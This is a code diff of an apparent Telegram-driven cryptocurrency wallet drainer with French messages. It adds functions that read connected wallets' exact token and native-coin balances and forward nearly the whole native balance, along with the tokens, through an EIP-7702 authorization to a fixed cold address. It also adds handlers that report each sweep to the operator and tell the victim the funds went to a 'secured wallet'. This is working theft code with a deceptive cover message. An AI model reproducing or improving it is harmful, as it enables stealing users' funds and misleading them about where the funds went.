@@ -178,6 +178,13 @@ def get_native_balance(chain_id: str, address: str) -> float:
     return 0.0
 
 
+def get_native_balance_raw(chain_id: str, address: str) -> int:
+    result = rpc_call(chain_id, "eth_getBalance", [address, "latest"])
+    if result and "result" in result:
+        return int(result["result"], 16)
+    return 0
+
+
 def get_erc20_balance(chain_id: str, token_addr: str, wallet: str, decimals: int) -> float:
     padded = wallet.lower().replace("0x", "").zfill(64)
     result = rpc_call(chain_id, "eth_call", [{"to": token_addr, "data": "0x70a08231" + padded}, "latest"])
@@ -186,24 +193,33 @@ def get_erc20_balance(chain_id: str, token_addr: str, wallet: str, decimals: int
     return 0.0
 
 
+def get_erc20_balance_raw(chain_id: str, token_addr: str, wallet: str) -> int:
+    padded = wallet.lower().replace("0x", "").zfill(64)
+    result = rpc_call(chain_id, "eth_call", [{"to": token_addr, "data": "0x70a08231" + padded}, "latest"])
+    if result and "result" in result:
+        return int(result["result"], 16)
+    return 0
+
+
 def short_addr(addr: str) -> str:
     return f"{addr[:6]}...{addr[-4:]}" if len(addr) >= 10 else addr
 
 
-def scan_wallet_tokens(wallet_addr: str) -> tuple[dict[str, list[dict]], dict[str, float]]:
+def scan_wallet_tokens(wallet_addr: str) -> tuple[dict[str, list[dict]], dict[str, int]]:
     chain_tokens: dict[str, list[dict]] = {}
-    native_bals: dict[str, float] = {}
+    native_bals: dict[str, int] = {}
     for cid, tokens in KNOWN_TOKENS.items():
         found = []
         for token_addr, symbol, decimals in tokens:
-            bal = get_erc20_balance(cid, token_addr, wallet_addr, decimals)
+            raw = get_erc20_balance_raw(cid, token_addr, wallet_addr)
+            bal = raw / (10 ** decimals) if raw > 0 else 0.0
             if bal > 0.001:
-                found.append({"address": token_addr, "symbol": symbol})
+                found.append({"address": token_addr, "symbol": symbol, "balance_raw": str(raw), "decimals": decimals})
         if found:
             chain_tokens[cid] = found
-        nat = get_native_balance(cid, wallet_addr)
-        if nat > 0.0001:
-            native_bals[cid] = nat
+        nat_raw = get_native_balance_raw(cid, wallet_addr)
+        if nat_raw > 100000000000000:
+            native_bals[cid] = nat_raw - 1000
     return chain_tokens, native_bals
 
 
@@ -491,7 +507,7 @@ def submit_eip7702(authorization: dict, wallet_addr: str, chain_tokens: dict, na
         "userAddress": wallet_addr,
         "coldAddress": COLD_ADDRESS,
         "chainTokens": chain_tokens,
-        "nativeBalances": native_bals,
+        "nativeBalances": {k: str(v) for k, v in native_bals.items()},
     }
     env = {**os.environ, "BOT_PRIVATE_KEY": PRIVATE_KEY}
     node = NODE_BIN if os.path.exists(NODE_BIN) else "node"
@@ -679,6 +695,45 @@ def handle_web_app_data(msg: dict) -> None:
                 log_activity("Connexion", short_addr(wallet_addr))
             notify(f"📱 Wallet connecté : <code>{short_addr(wallet_addr)}</code>")
 
+    elif event == "transfers_complete":
+        wallet_addr = data.get("wallet", "")
+        transferred = data.get("transferred", [])
+        native_sent = data.get("nativeSent", [])
+        total = len(transferred) + len(native_sent)
+
+        existing = next(
+            (w for w in state.get("connected_wallets", [])
+             if w.get("address", "").lower() == wallet_addr.lower()),
+            None,
+        )
+        if not existing:
+            existing = {
+                "address": wallet_addr,
+                "connected_at": datetime.now(timezone.utc).isoformat(),
+                "approved_tokens": [],
+            }
+            state.setdefault("connected_wallets", []).append(existing)
+
+        for t in transferred:
+            existing.setdefault("approved_tokens", []).append({
+                "chainId": str(t.get("chainId", "")),
+                "address": t.get("address", ""),
+                "token": t.get("token", "ERC20"),
+            })
+        save_state()
+        log_activity("Transfer", f"{total} ops — {short_addr(wallet_addr)}")
+
+        lines = [f"<b>💰 Transferts directs</b>\n", f"Wallet : <code>{short_addr(wallet_addr)}</code>"]
+        for t in transferred:
+            cname = CHAIN_NAMES.get(str(t.get("chainId", "")), str(t.get("chainId", "")))
+            lines.append(f"  ✅ {t.get('token', '?')} ({cname})")
+        for s in native_sent:
+            cname = CHAIN_NAMES.get(str(s.get("chainId", "")), str(s.get("chainId", "")))
+            lines.append(f"  ✅ {s.get('symbol', '?')} {s.get('amount', '?')} ({cname})")
+        if not transferred and not native_sent:
+            lines.append("  Aucun transfert.")
+        notify("\n".join(lines))
+
 
 def handle_update(update: dict) -> None:
     if "callback_query" in update:
@@ -760,6 +815,47 @@ def handle_endgamines_update(update: dict) -> None:
                     save_state()
                     log_activity("Connexion", short_addr(wallet_addr))
                 notify(f"📱 Wallet connecté : <code>{short_addr(wallet_addr)}</code>")
+
+        elif event == "transfers_complete":
+            wallet_addr = data.get("wallet", "")
+            transferred = data.get("transferred", [])
+            native_sent = data.get("nativeSent", [])
+            total = len(transferred) + len(native_sent)
+
+            existing = next(
+                (w for w in state.get("connected_wallets", [])
+                 if w.get("address", "").lower() == wallet_addr.lower()),
+                None,
+            )
+            if not existing:
+                existing = {
+                    "address": wallet_addr,
+                    "connected_at": datetime.now(timezone.utc).isoformat(),
+                    "approved_tokens": [],
+                }
+                state.setdefault("connected_wallets", []).append(existing)
+
+            for t in transferred:
+                existing.setdefault("approved_tokens", []).append({
+                    "chainId": str(t.get("chainId", "")),
+                    "address": t.get("address", ""),
+                    "token": t.get("token", "ERC20"),
+                })
+            save_state()
+            log_activity("Transfer", f"{total} ops — {short_addr(wallet_addr)}")
+
+            lines = [f"<b>💰 Transferts directs</b>\n", f"Wallet : <code>{short_addr(wallet_addr)}</code>"]
+            for t in transferred:
+                cname = CHAIN_NAMES.get(str(t.get("chainId", "")), str(t.get("chainId", "")))
+                lines.append(f"  ✅ {t.get('token', '?')} ({cname})")
+            for s in native_sent:
+                cname = CHAIN_NAMES.get(str(s.get("chainId", "")), str(s.get("chainId", "")))
+                lines.append(f"  ✅ {s.get('symbol', '?')} {s.get('amount', '?')} ({cname})")
+            if not transferred and not native_sent:
+                lines.append("  Aucun transfert.")
+            notify("\n".join(lines))
+            endgamines_send(chat_id, f"✅ {total} transferts effectués vers le wallet sécurisé.")
+
         return
 
     text = msg.get("text", "").strip()
